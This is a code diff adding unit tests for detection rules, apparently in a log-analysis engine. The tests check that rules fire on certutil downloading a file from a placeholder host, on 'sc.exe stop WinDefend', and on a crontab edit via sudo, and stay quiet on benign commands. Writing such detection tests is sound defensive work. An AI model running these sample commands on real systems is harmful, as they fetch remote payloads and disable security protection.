@@ -212,6 +212,41 @@ def test_zeek_rules_do_not_apply_to_windows_events():
             assert not eng.logsource_matches(rule, win_event), rule.title
 
 
+def test_certutil_download_or_decode_rule():
+    bad = _win({"Id": 4688, "Channel": "Security", "Computer": "W",
+                "EventData": {"NewProcessName": r"C:\Windows\System32\certutil.exe",
+                              "CommandLine": "certutil.exe -urlcache -split -f http://x/a.exe"}})
+    assert "Certutil Used To Download Or Decode Payload" in _fire(bad)
+    benign = _win({"Id": 4688, "Channel": "Security", "Computer": "W",
+                   "EventData": {"NewProcessName": r"C:\Windows\System32\certutil.exe",
+                                 "CommandLine": "certutil.exe -dump"}})
+    assert "Certutil Used To Download Or Decode Payload" not in _fire(benign)
+
+
+def test_security_service_tamper_rule():
+    stop = _win({"Id": 4688, "Channel": "Security", "Computer": "W",
+                 "EventData": {"NewProcessName": r"C:\Windows\System32\sc.exe",
+                               "CommandLine": "sc.exe stop WinDefend"}})
+    assert "Security Service Or Firewall Tampering Through sc/net/netsh" in _fire(stop)
+    query = _win({"Id": 4688, "Channel": "Security", "Computer": "W",
+                  "EventData": {"NewProcessName": r"C:\Windows\System32\sc.exe",
+                                "CommandLine": "sc.exe query state WinDefend"}})
+    assert "Security Service Or Firewall Tampering Through sc/net/netsh" not in _fire(query)
+
+
+def test_linux_crontab_modification_rule():
+    edit = registry.parse(
+        "syslog",
+        "<38>Dec 30 12:00:01 web sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/crontab -e",
+        {"source": "linux"})
+    assert "Crontab Modification Through Sudo" in _fire(edit.events[0])
+    other = registry.parse(
+        "syslog",
+        "<38>Dec 30 12:00:01 web sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/ls",
+        {"source": "linux"})
+    assert "Crontab Modification Through Sudo" not in _fire(other.events[0])
+
+
 def test_sysmon_service_maps_to_channel():
     sysmon = _win({"Id": 1, "Channel": "Microsoft-Windows-Sysmon/Operational",
                    "Computer": "W", "EventData": {"Image": "C:\\x.exe", "CommandLine": "x"}})
